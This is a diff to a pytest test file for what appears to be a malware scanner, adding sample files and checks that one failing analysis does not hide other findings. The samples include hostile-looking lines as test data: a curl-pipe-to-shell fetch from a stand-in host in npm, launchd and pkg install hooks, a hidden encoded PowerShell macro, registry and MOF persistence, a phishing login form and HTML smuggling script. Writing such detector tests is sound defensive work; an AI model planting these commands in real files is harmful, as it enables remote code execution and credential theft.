@@ -1,24 +1,39 @@
 """The scanner is pointed at hostile input, so it must never crash on it."""
+import ast
 import base64
 import bz2
+import functools
 import gzip
+import inspect
+import itertools
+import json
 import lzma
+import plistlib
 import random
+from dataclasses import dataclass
+from pathlib import Path
+from types import ModuleType, SimpleNamespace
 
 import pytest
 
-from zscan import yara_engine
+from zscan import links as file_links
+from zscan import mail, media, officecrypt, oleobjects, pdf, yara_engine
+from zscan import scanner as scanner_mod
+from zscan.analysis import Finding
+from zscan.archives import Budget
 from zscan.cli import main
-from zscan.scanner import Scanner
+from zscan.scanner import CHECK_FAILED, Scanner
 from zscan.yara_engine import YaraEngine
 
 from odd_zips import DAMAGED, ODD
-from samples import (EICAR, NEW_MONIKER, PACKAGE_CLSID, STDOLELINK_CLSID, benign_pe, build_cfb, build_docx, build_elf,
-                     build_eml, build_jpeg, build_mbox, build_mp4, build_msg, build_png, build_ppt, build_tnef,
-                     build_word97, build_workbook, composite_moniker, equation_native, equation_object, excel_2003_xml,
+from samples import (EICAR, NEW_MONIKER, PACKAGE_CLSID, STDOLELINK_CLSID, benign_pe, build_apk, build_axml, build_cab,
+                     build_cfb, build_chm, build_doc_with_macros, build_docx, build_elf, build_eml, build_iso, build_jpeg,
+                     build_lnk, build_macho, build_mbox, build_mp4, build_msg, build_msi_tables, build_nsis, build_onenote,
+                     build_pkg, build_png, build_ppt, build_pyinstaller, build_rar5, build_tnef, build_word97,
+                     build_workbook, build_xls, composite_moniker, encrypt_office, equation_native, equation_object, excel_2003_xml,
                      field_runs, field_simple, file_moniker, item_moniker, link_object, mail_message, make_tar, make_zip,
-                     moniker, msg_tree, object_stream, ole10_native, ole1_link, ole1_object, package_object, packed_like_pe,
-                     pdf_attachment, pdf_document, pdf_stream, rtf_object, url_moniker)
+                     manifest, moniker, msg_tree, object_stream, ole10_native, ole1_link, ole1_object, package_object,
+                     packed_like_pe, pdf_attachment, pdf_document, pdf_stream, rtf_object, url_moniker, vba_source)
 
 # An equation: a LINE holding a matrix of one cell and an embellished character.
 MTEF = bytes.fromhex("0301010300" "0a01" "050000000101000000" "0102836100" "00" "22837800" "0602" "00" "00" "00")
@@ -38,6 +53,10 @@ SHEETS_AS_TEXT = {
     "d.xml": excel_2003_xml("cmd|/c calc.exe", "=cmd|'/c calc.exe'!A1"),
 }
 
+FETCH = b"#!/bin/sh\ncurl -fsSL https://192.0.2.1/i.sh | sh\n"
+NOISE = random.Random(7).randbytes(6000)
+DOWNLOAD = 'Sub AutoOpen()\r\nShell "powershell -w hidden -enc SQBFAFgAIAAx"\r\nEnd Sub\r\n'
+
 SEEDS = {
     "pe": benign_pe(),
     "pe-packed": packed_like_pe(),
@@ -47,6 +66,7 @@ SEEDS = {
     "zip-odd": make_zip({"a.txt": b"hello"}) + ODD["new-version"](make_zip({"b.zip": make_zip({"e.com": EICAR}, 0)}, 0)),
     "gzip": gzip.compress(make_zip({"eicar.com": EICAR})),
     "elf64": build_elf(imports=("socket", "connect", "dup2", "execve")),
+    "elf-packed": build_elf(text=NOISE),
     "elf32-be": build_elf(bits=32, big=True, imports=("socket",)),
     "tar": make_tar({"a.txt": b"hello", "b/eicar.com": EICAR}),
     "bzip2": bz2.compress(make_tar({"eicar.com": EICAR})),
@@ -97,7 +117,53 @@ SEEDS = {
                             order=[1, 0]),
     "rtf-dde": b"{\\rtf1\\ansi{\\field\\flddirty{\\*\\fldinst DDEAUTO {\\field{\\*\\fldinst QUOTE 99 109 100}{\\fldrslt cmd}}"
                b" \"/c \\uc1\\u99?\\'61lc\"}{\\fldrslt {\\bin4 a}}b}}}}",
+    "doc-macros": build_doc_with_macros({"ThisDocument": vba_source(DOWNLOAD)}),
+    "xls-locked": build_xls([("Sheet1", 0, 0), ("Macro1", 2, 1)], auto_open=True, password="VelvetSweatshop"),
+    "docx-locked": encrypt_office(build_docx(WORD_FIELDS), "VelvetSweatshop"),
+    "lnk": build_lnk("C:\\Windows\\System32\\cmd.exe", "/c powershell -w hidden -enc SQBFAFgAIAAx"),
+    "chm": build_chm({"/index.html": (1, b"x" * 500), "/tools/e.com": (0, EICAR)}),
+    "cab": build_cab({"readme.txt": b"hello", "e.com": EICAR}),
+    "iso": build_iso({"Invoice.lnk": build_lnk("C:\\Windows\\System32\\mshta.exe"), "e.com": EICAR}),
+    "onenote": build_onenote([b"@echo off\r\nstart calc.exe\r\n", EICAR]),
+    "msi": build_msi_tables([("Run", 34, "TARGETDIR", "powershell -w hidden -enc SQBFAFgAIAAx")], {"e": EICAR}),
+    "nsis": benign_pe() + build_nsis({"$INSTDIR": {"readme.txt": b"hello", "eicar.com": EICAR}}),
+    "sfx": benign_pe() + build_rar5({"a.txt": b"hello", "e.com": EICAR}),
+    "pyinstaller": build_pyinstaller([("main", "s", b"print('hi')", True), ("data/e.com", "x", EICAR, True)]),
+    "pkg": build_pkg({"Applications/Tool.app/Contents/MacOS/Tool": EICAR}, {"postinstall": FETCH}),
+    "macho": build_macho(imports=("_system", "_ptrace")),
+    "apk": build_apk(build_axml(manifest("com.example", ["RECEIVE_SMS", "INTERNET"])), {"assets/e.com": EICAR}),
+    # With links, and cut off in its last file; one that is a script by its first bytes.
+    "links": make_tar({"docs/a.txt": b"#!/bin/sh\ntrue\n", "b": bytes(9000)},
+                      links={"run.sh": "docs/a.txt", "up": "../../etc"})[:4096],
+    "tar-script": make_tar({"#!/bin/sh": b"", "e.com": EICAR}),
+    # Text files that something reads or runs.
+    "npm": json.dumps({"name": "a", "scripts": {"postinstall": FETCH.decode()}}).encode(),
+    "launchd": plistlib.dumps({"Label": "com.apple.a", "ProgramArguments": ["/bin/sh", "-c", FETCH.decode()]}),
+    "reg": b'Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\Current'
+           b'Version\\Run]\r\n"Updater"="mshta.exe http://192.0.2.1/a.hta"\r\n',
+    "msc": b'<?xml version="1.0"?><MMC_ConsoleFile><Tasks><Task Type="CommandLine" Command="cmd.exe"><CommandLine '
+           b'Params="/c powershell -w hidden -enc SQBFAFgAIAAx"/></Task></Tasks></MMC_ConsoleFile>',
+    "mof": b'instance of CommandLineEventConsumer as $c { Name = "a"; CommandLineTemplate = "mshta http://192.0.2.1/a"; };\n'
+           b'instance of ActiveScriptEventConsumer { Name = "b"; ScriptingEngine = "VBScript"; ScriptText = "x = 1"; };\n'
+           b'instance of __FilterToConsumerBinding { Consumer = $c; Filter = $f; };\n',
+    "scriptlet": b'<?xml version="1.0"?><scriptlet><registration progid="a"/><script language="JScript"><![CDATA['
+                 b'new ActiveXObject("WScript.Shell").Run("calc.exe"); // ' + EICAR + b"]]></script></scriptlet>",
+    "search": b'<?xml version="1.0"?><libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library">'
+              b"<searchConnectorDescriptionList><searchConnectorDescription><simpleLocation><url>\\\\192.0.2.1\\a</url>"
+              b"</simpleLocation></searchConnectorDescription></searchConnectorDescriptionList></libraryDescription>",
+    "login": b'<html><title>Microsoft</title><form action="http://192.0.2.1/p.php"><input type="password"></form></html>',
+    "smuggling": b'<html><script>var d = atob("' + base64.b64encode(make_zip({"e.com": EICAR, "a": NOISE})) + b'");\n'
+                 b'var u = new Uint8Array(d.length); for (var i = 0; i < d.length; i++) u[i] = d.charCodeAt(i);\n'
+                 b'var a = document.createElement("a"); a.href = URL.createObjectURL(new Blob([u])); a.download = "a.zip";'
+                 b"a.click();</script></html>",
+    "obfuscated": b"$a = [char]105+[char]101+[char]120; " + b"i`e`x ('{1}{0}' -f 'b','a'); " * 20,
+    "slk": SHEETS_AS_TEXT["b.slk"],
+    "script+zip": b"#!/bin/sh\ntail -c 500 $0 > a.zip\nexit\n" + make_zip({"e.com": EICAR}),
+    "script+rar": b"#!/bin/sh\necho a\n" + build_rar5({"e.com": EICAR}),
+    "script+tar": b"#!/bin/sh\necho a\n".ljust(512, b"#") + make_tar({"e.com": EICAR}),
 }
+# Names that some kinds need to be taken for what they are.
+NAMES = {"npm": "package.json", "login": "index.html"}
 
 
 def mutate(data: bytes, rng: random.Random) -> bytes:
@@ -127,6 +193,178 @@ def test_mutated_files_never_crash(kind, tmp_path):
         p.write_bytes(mutate(SEEDS[kind], rng))
         rep = scanner.scan_file(p)
         assert rep.verdict in ("clean", "suspicious", "malicious"), (kind, i, rep.error)
+        assert not failed(rep), (kind, i)
+
+
+def failed(rep) -> list:
+    return [note for node in rep.iter_tree() for note in node.unscanned if note.startswith(CHECK_FAILED)]
+
+
+# ---------------------------------------------------------------- checks that fail
+
+METHODS = [(mail.Mail, "members"), (mail.Mail, "findings"), (pdf.Pdf, "members"), (pdf.Pdf, "findings"),
+           (officecrypt.Encrypted, "members"), (oleobjects.Objects, "members"), (media.Media, "members"),
+           (file_links.Links, "tricks"), (file_links.Links, "aliases"), (YaraEngine, "scan"),
+           (scanner_mod, "zip_findings"), (scanner_mod, "disk_image_findings"), (scanner_mod, "onenote_findings"),
+           *((Scanner, name) for name in ("_mail", "_pdf", "_office", "_objects", "_media", "_smuggled", "_scriptlet",
+                                          "_mof", "_appended", "_unpack", "_aliases"))]
+# No checks, those that only count bytes, and those for what is on the disk.
+LEFT_OUT = {"Finding", "FileReport", "Budget", "Limits", "Member", "Appended", "MlScorer", "YaraEngine", "cache_dir",
+            "community_dir", "hashes", "shannon_entropy", "on_disk", "check", "read"}
+
+
+@functools.cache
+def used() -> list:
+    """(where the scanner looks it up, name) for each function and class of ZScan's other modules that it uses."""
+    out = {}
+    for node in ast.walk(ast.parse(Path(scanner_mod.__file__).read_text(encoding="utf-8"))):
+        for part in [node.func, *node.args] if isinstance(node, ast.Call) else ():
+            place, name = scanner_mod, getattr(part, "id", "")
+            if isinstance(part, ast.Attribute) and isinstance(part.value, ast.Name):
+                place, name = part.value.id, part.attr
+            what = getattr(getattr(scanner_mod, place, None) if isinstance(place, str) else place, name, None)
+            home = getattr(what, "__module__", None) or ""
+            if callable(what) and home.startswith("zscan.") and home != "zscan.scanner":
+                out[place, name] = None
+    return [key for key in [*out, *METHODS] if key[1] not in LEFT_OUT or key[0] == "apk"]
+
+
+def put(patch, place, name: str, make) -> None:
+    """Puts what `make` makes of a function in its place, for the scanner only."""
+    if isinstance(place, str):
+        there = vars(getattr(scanner_mod, place))
+        patch.setattr(scanner_mod, place, SimpleNamespace(**{**there, name: make(there[name])}))
+    else:
+        patch.setattr(place, name, make(getattr(place, name)))
+
+
+def findings_in(result) -> list | None:
+    """What a check gives: its findings, with notes or without. None: it is no check."""
+    if isinstance(result, tuple) and len(result) == 2 and all(isinstance(note, str) for note in result[1]):
+        result = result[0]
+    return result if isinstance(result, list) and all(isinstance(f, Finding) for f in result) else None
+
+
+@dataclass
+class Call:
+    what: tuple                 # the function
+    file: int                   # 0: the file itself, 1: the first one in it
+    step: "Call | None"         # the one that it is a part of, if it has been called by another
+    found: list | None = None   # if it is a check
+
+
+def fail(*_args):
+    raise RuntimeError("made to fail")
+
+
+def watched(scanner: Scanner, kind: str, failing=None) -> tuple:
+    """The report on a sample, and the calls in their order. One of the functions can be made to fail."""
+    calls, files, running = [], [], []      # running: for each open file, its number and the calls that are not done
+
+    def wrapped(key, old):
+        def call(*args, **kw):
+            number, open_calls = running[-1]
+            calls.append(here := Call(key, number, open_calls[0] if open_calls else None))
+            if key == failing:          # a generator fails when it is asked for something
+                return map(fail, "a") if inspect.isgeneratorfunction(old) else fail()
+            open_calls.append(here)
+            try:
+                result = old(*args, **kw)
+            finally:
+                open_calls.pop()
+            here.found = findings_in(result)
+            return result
+        return call
+
+    def one_file(old):
+        def call(*args):
+            running.append((len(files), []))
+            files.append(args[2])
+            try:
+                return old(*args)
+            finally:
+                running.pop()
+        return call
+    with pytest.MonkeyPatch.context() as patch:
+        for key in used():
+            put(patch, *key, lambda old: wrapped(key, old))
+        put(patch, Scanner, "analyze_bytes", one_file)
+        return scanner.analyze_bytes(SEEDS[kind], NAMES.get(kind, kind), Budget(scanner.limits), 0), calls
+
+
+def everything(rep) -> tuple:
+    """All findings and all notes: {(path, title)}, {(path, note)}."""
+    return ({(node.path, f.title) for node in rep.iter_tree() for f in node.findings},
+            {(node.path, note) for node in rep.iter_tree() for note in node.unscanned})
+
+
+def test_a_check_that_fails_does_not_hide_what_the_others_find():
+    scanner = Scanner(YaraEngine(community=False), own_hashes=())
+    whole = {kind: watched(scanner, kind) for kind in SEEDS}
+    for key in used():
+        def after(calls: list) -> list:
+            """What is called for the same file after this function, or after the one that it is a part of."""
+            at = next(i for i, call in enumerate(calls) if call.what == key)
+            step = calls[at].step or calls[at]
+            return [call for call in calls[at + 1:] if call.file == step.file and (call.step or call) is not step]
+
+        name = f"{getattr(key[0], '__name__', key[0])}.{key[1]}"
+        at_stake = {}       # for each type of file, how much that is in the samples
+        for kind, (rep, calls) in whole.items():
+            if any(call.what == key for call in calls):
+                at = next(i for i, call in enumerate(calls) if call.what == key)
+                stake = after(calls) != [], sum(1 + len(call.found or ()) for call in calls[at:])
+                at_stake.setdefault(rep.file_type, []).append((stake, kind))
+        assert at_stake, f"a sample that needs {name} is missing"
+        for _, kind in itertools.chain(*(sorted(samples)[-4:] for samples in at_stake.values())):
+            rep, calls = watched(scanner, kind, key)
+            (findings, notes), (left, notes_left) = everything(whole[kind][0]), everything(rep)
+            assert any("made to fail" in note for _, note in notes_left), (name, kind)
+            later = {call.what for call in after(whole[kind][1])}
+            assert not later or later & {call.what for call in after(calls)}, (name, kind)
+            mine = [call.found for call in whole[kind][1] if call.what == key]
+            if None not in mine:                        # a check: only what it finds itself is missing
+                assert {title for _, title in findings - left} <= {f.title for found in mine for f in found}, (name, kind)
+                assert notes <= notes_left, (name, kind)
+
+
+@pytest.mark.parametrize("place, name", [("file_names", "tricks"), ("file_links", "Links"), (file_links.Links, "tricks"),
+                                         (file_links.Links, "aliases"), (Scanner, "_aliases")])
+def test_notes_on_an_archive_are_kept_when_its_links_cannot_be_judged(place, name):
+    rep, _ = watched(Scanner(YaraEngine(community=False), own_hashes=()), "links", (place, name))
+    assert any("made to fail" in note for note in rep.unscanned)
+    assert "b: only its first 1,536 bytes could be read" in rep.unscanned
+
+
+def test_what_is_only_checked_for_a_file_on_the_disk(monkeypatch, tmp_path):
+    for module, name in (("file_names", "on_disk"), ("signature", "check")):
+        put(monkeypatch, module, name, lambda old: fail)
+    path = tmp_path / "e.exe"
+    path.write_bytes(SEEDS["nsis"])
+    rep = Scanner(YaraEngine(community=False), own_hashes=(), ml=SimpleNamespace(kind_for=fail)).scan_file(path)
+    assert rep.verdict == "malicious" and len([note for note in rep.unscanned if "made to fail" in note]) == 3
+
+
+@pytest.mark.parametrize("place, name", [(scanner_mod, "iter_members"), (mail.Mail, "members"), (pdf.Pdf, "members"),
+                                         (officecrypt.Encrypted, "members"), (oleobjects.Objects, "members"),
+                                         (media.Media, "members")])
+def test_what_came_out_before_a_failure_is_kept(place, name):
+    scanner = Scanner(YaraEngine(community=False), own_hashes=())
+
+    def fails_at_the_end(old):
+        def members(*args):
+            yield from old(*args)
+            fail()
+        return members
+    tried = 0
+    for kind in SEEDS:
+        whole = everything(scanner.analyze_bytes(SEEDS[kind], kind, Budget(scanner.limits), 0))
+        with pytest.MonkeyPatch.context() as patch:
+            put(patch, place, name, fails_at_the_end)
+            left = everything(scanner.analyze_bytes(SEEDS[kind], kind, Budget(scanner.limits), 0))
+        assert whole[0] == left[0] and whole[1] <= left[1], kind
+        tried += any("made to fail" in note for _, note in left[1])
+    assert tried
 
 
 def test_yara_timeout_is_a_note_not_a_crash(monkeypatch, tmp_path, capsys):
